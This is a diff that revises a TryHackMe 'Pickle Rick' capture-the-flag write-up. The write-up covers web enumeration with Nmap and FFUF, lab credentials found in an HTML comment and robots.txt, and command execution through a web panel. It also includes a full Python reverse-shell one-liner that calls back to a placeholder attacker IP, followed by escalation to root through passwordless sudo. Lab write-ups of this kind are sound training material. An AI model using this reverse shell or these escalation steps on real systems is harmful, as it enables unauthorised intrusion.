@@ -1,49 +1,47 @@
-# TryHackMe: Pickle Rick
+# Pickle Rick
 
-## Overview
+## Enumeration
 
-Pickle Rick is a beginner Linux and web-exploitation room. The objective is to help Rick recover three ingredients by locating information on the web server, obtaining command execution, gaining a shell, and investigating the target filesystem.
-
-This write-up follows the steps I actually performed during my room session. Commands and findings are based on my notes and terminal logs. Where a screenshot was not captured for a step, I describe the action without inventing terminal output.
-
-## 1. Initial enumeration
-
-I started by scanning the target with Nmap:
+I started with an Nmap scan of the target:
 
 ```bash
-nmap -sC -sV -O -T4 TARGET_IP
+nmap -sC -sV -O -T4 10.146.168.185
 ```
 
-The target was reachable, and the scan identified two open TCP ports:
+The scan found two open TCP ports:
 
-| Port | Service | Version / information |
+| Port | Service | Detected version |
 |---|---|---|
 | 22/tcp | SSH | OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 |
 | 80/tcp | HTTP | Apache httpd 2.4.41 (Ubuntu) |
 
-The HTTP title was `Rick is sup4r cool`. Since port 80 was open, I moved to the website in Firefox.
+The HTTP title was `Rick is sup4r cool`, so I opened the web server in Firefox.
 
-## 2. Inspecting the website source
+![Target homepage](images/pickle-rick-homepage.png)
 
-The homepage contained the room's Rick-themed message. I opened Firefox Developer Tools and inspected the page's HTML. An HTML comment contained the username:
+## Finding the username in the page source
+
+I opened Firefox Developer Tools and inspected the homepage HTML. There was a comment in the source containing a username:
 
 ```html
 <!--Note to self, remember username! Username: R1ckRul3s-->
 ```
 
-This gave me the username `R1ckRul3s`. I still needed the password, so I moved on to web-content discovery.
+I saved `R1ckRul3s` as the username. I still needed the password, so I moved on to discovering other files on the web server.
 
-## 3. Web-content discovery with FFUF
+![Username in the page source](images/pickle-rick-username.png)
 
-I used FFUF with the SecLists common web-content wordlist and checked for common extensions:
+## Finding the password with FFUF
+
+I used FFUF with the SecLists `common.txt` wordlist and checked for HTML, PHP, and TXT files:
 
 ```bash
-ffuf -u http://TARGET_IP/FUZZ \
-  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+ffuf -u http://10.146.168.185/FUZZ \\
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \\
   -mc 200 -t 100 -e .html,.php,.txt
 ```
 
-The scan found these paths with HTTP 200 responses:
+The scan returned these paths with HTTP 200 responses:
 
 ```text
 index.html
@@ -51,37 +49,50 @@ login.php
 robots.txt
 ```
 
-I opened `robots.txt` in Firefox. It contained the password. The password is redacted in this public repository copy.
+I opened `robots.txt` in Firefox. It contained the password:
 
-At this point, I had both pieces of login information: the username from the HTML comment and the password from `robots.txt`.
+```text
+Wubbalubbadubdub
+```
 
-## 4. Logging into the Rick Portal
+I now had the credentials needed to access the portal:
 
-I browsed to the discovered `login.php` page and signed in with the username and password. After logging in, I reached the Rick Portal. Its navigation included a **Commands** section with a Command Panel.
+```text
+Username: R1ckRul3s
+Password: Wubbalubbadubdub
+```
 
-Before attempting the reverse shell, I tested command execution directly in the Command Panel by entering:
+![Password in robots.txt](images/pickle-rick-robots.png)
+
+## Logging in and testing command execution
+
+I opened `login.php` and signed in with the credentials I had found. After logging in, I reached the Rick Portal and opened its **Commands** section.
+
+Before setting up a reverse shell, I tested the Command Panel with:
 
 ```bash
 whoami
 ```
 
-I did this first to identify which Linux account the web application was using to execute commands. This was an initial check from the browser-based panel, before I had an interactive shell. After testing `whoami`, I moved on to establishing a reverse-shell connection so I could interact with the target from my own terminal.
+I did this while I was still using the browser. It was a quick way to check which Linux account the web application used to run commands. Only after this check did I set up the listener and send the reverse-shell command.
 
-## 5. Getting a reverse shell
+![Rick Portal Command Panel](images/pickle-rick-command-panel.png)
 
-I started a Netcat listener on my own machine, listening on port 8001:
+## Getting a reverse shell
+
+On my machine, I started a Netcat listener on port `8001`:
 
 ```bash
 nc -lvnp 8001
 ```
 
-Then I submitted this Python reverse-shell command through the portal's Command Panel. I replaced the callback address with my own machine's reachable IP address:
+I then submitted the following Python reverse-shell command through the portal's Command Panel. I replaced `YOUR_TUN0_IP` with the IP address of my machine on the TryHackMe VPN:
 
 ```bash
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_TUN0_IP",8001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/sh")'
 ```
 
-The listener received a connection from the target. I checked the account and listed the current directory:
+The Netcat listener received a connection from the target. I checked the current user and listed the files in the working directory:
 
 ```bash
 id
@@ -94,59 +105,59 @@ The shell was running as `www-data`:
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-The web directory contained the first ingredient file, `Sup3rS3cretPickl3Ingred.txt`, along with `clue.txt` and the web application files.
+The current directory was the web root, `/var/www/html`. It contained the first ingredient file, `Sup3rS3cretPickl3Ingred.txt`, as well as `clue.txt` and the website files.
 
-## 6. First ingredient
+## First ingredient
 
-I read the ingredient file directly from the current directory:
+I read the first ingredient from the web root:
 
 ```bash
 cat Sup3rS3cretPickl3Ingred.txt
 ```
 
-The ingredient value is intentionally redacted in this public write-up:
+The value is hidden here:
 
 ```text
 flag{hidden}
 ```
 
-## 7. Improving the reverse-shell interaction
+## Fixing the shell interaction
 
-The initial shell worked, but I attempted to improve terminal interaction. First, I ran:
+The reverse shell was connected, but I wanted better terminal interaction. I first ran:
 
 ```bash
 SHELL=/bin/bash script -q /dev/null
 ```
 
-Then I tried to spawn Bash through Python:
+I then tried to spawn Bash through Python:
 
 ```bash
 python -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
-That command did not work because the target did not have a `python` command available; the system suggested `python3` instead. I pressed `Ctrl + Z` to suspend the foreground Netcat session on my local terminal, then ran:
+That attempt failed because the target did not have a `python` command available. The system suggested `python3` instead. I pressed `Ctrl + Z` to suspend the foreground Netcat session on my local terminal, then ran:
 
 ```bash
 stty raw -echo && fg
 ```
 
-This restored the foreground session with raw terminal input enabled, making the shell easier to interact with. The command and its output are preserved in my original `ttyupgrade.txt` notes.
+This brought the Netcat session back to the foreground with raw terminal input enabled. After that, I could interact with the shell more comfortably. The commands and terminal output are in the session log.
 
-## 8. Finding the second ingredient
+## Finding the second ingredient
 
-I read the clue file:
+I read the clue file from the web root:
 
 ```bash
 cat clue.txt
 ```
 
-It said:
+The clue said:
 
 ```text
 Look around the file system for the other ingredient.
 ```
 
-I followed the clue by exploring the filesystem. From `/var/www/html`, I moved up through the directory tree and then checked `/home`:
+I followed it by moving up from `/var/www/html` to the filesystem root, then entering `/home`:
 
 ```bash
 cd ..
@@ -155,97 +166,89 @@ cd home
 ls
 ```
 
-The `/home` directory contained `rick` and `ubuntu`. I entered Rick's home directory:
+The directory listing showed `rick` and `ubuntu`. I went into Rick's home directory and listed its contents:
 
 ```bash
 cd rick
 ls
 ```
 
-There was a file named `second ingredients`. Because the filename contained a space, I surrounded it with quotes when reading it:
+There was a file named `second ingredients`. Since the filename contains a space, I used quotes around it when reading the file:
 
 ```bash
 cat "second ingredients"
 ```
 
-The second ingredient value is redacted:
+The second ingredient is hidden here:
 
 ```text
 flag{hidden}
 ```
 
-During this exploration I also made two harmless command/path mistakes that are present in my terminal log: I tried `la -la` instead of `ls -la`, and later typed `ubintu` instead of `ubuntu`. Neither changed the attack path.
+While exploring, I made two small typing mistakes that are visible in my terminal log. I entered `la -la` instead of `ls -la`, then typed `ubintu` instead of `ubuntu`. Both commands returned errors, and I corrected them before continuing.
 
-## 9. Local privilege-enumeration checks
+## Checking privileges as www-data
 
-After finding the second ingredient, I continued enumerating the system. I checked the identity of the current account:
+After finding the second ingredient, I continued checking the system for a way to reach the final one. I confirmed that the shell was still running as `www-data`:
 
 ```bash
 id
 whoami
 ```
 
-The shell was still running as `www-data`.
-
-I also searched for a file matching the phrase `final ingredient`:
+I searched for files with `final ingredient` in their names:
 
 ```bash
 find / -name *"final ingredient"* 2>/dev/null
 ```
 
-Then I checked for SUID files:
+The search did not return a matching file. I then checked for SUID files:
 
 ```bash
 find / -perm 4000 2>/dev/null
 find / -type f -perm -4000 2>/dev/null
 ```
 
-The SUID search returned standard system binaries and helpers, including `sudo`. I then checked the sudo permissions assigned to `www-data`:
+The second search listed SUID executables, including `sudo`. I checked the sudo permissions for the current account:
 
 ```bash
 sudo -l
 ```
 
-The important part of the output was:
+The relevant part of the output was:
 
 ```text
 User www-data may run the following commands on ip-10-146-168-185:
     (ALL) NOPASSWD: ALL
 ```
 
-This means `www-data` was permitted to run any command as any user, including root, without being prompted for a password. This was the privilege-escalation path; I did not need to exploit a kernel vulnerability or crack another password.
+This showed that `www-data` could run any command as any user without entering a password. That was the privilege-escalation path. There was no need to exploit a kernel vulnerability or crack another account's password.
 
-## 10. Root access and the third ingredient
+## Getting root and reading the third ingredient
 
-I first mistyped the command as `sudo i`, which returned an error because `i` was interpreted as a command. I corrected it and started a root login shell:
+I first mistyped the command as `sudo i`, which returned an error because `sudo` treated `i` as the command to run. I corrected it with:
 
 ```bash
 sudo -i
 ```
 
-The prompt changed to `root`, confirming that the privilege change succeeded. I listed the root directory and read the third ingredient:
+The prompt changed to `root`, confirming that I had a root shell. I listed the root directory and read the third ingredient:
 
 ```bash
 ls
 cat 3rd.txt
 ```
 
-The third ingredient value is redacted:
+The third ingredient is hidden here:
 
 ```text
 flag{hidden}
 ```
 
-## 11. What I learned
+## Takeaways
 
-- **Source-code inspection:** Browser Developer Tools can expose useful information left in HTML comments.
-- **Content discovery:** FFUF can identify common web paths that are not linked from the homepage.
-- **Information disclosure:** A password stored in `robots.txt` is exposed to anyone who requests that file.
-- **Command execution:** The portal's Command Panel accepted operating-system commands, which I used to establish a reverse shell.
-- **Shell handling:** `Ctrl + Z` followed by `stty raw -echo && fg` helped restore interactive terminal control for the Netcat session.
-- **Linux enumeration:** Reading the clue and exploring `/home` led to the second ingredient.
-- **Sudo misconfiguration:** `NOPASSWD: ALL` granted `www-data` unrestricted sudo access, allowing a direct switch to root with `sudo -i`.
-
-## Notes
-
-Ingredient values and the reverse-shell callback address are redacted or replaced with placeholders in this public copy. The original screenshots and terminal logs remain in the local evidence package used to prepare this write-up.
+- Inspecting the HTML source revealed a username that was not shown on the page itself.
+- FFUF found `login.php` and `robots.txt`, which led to the portal and its password.
+- The Command Panel allowed operating-system commands to run as `www-data`.
+- The clue in the web root pointed me toward `/home/rick` for the second ingredient.
+- The `sudo -l` output exposed unrestricted passwordless sudo access for `www-data`, which made `sudo -i` enough to become root.
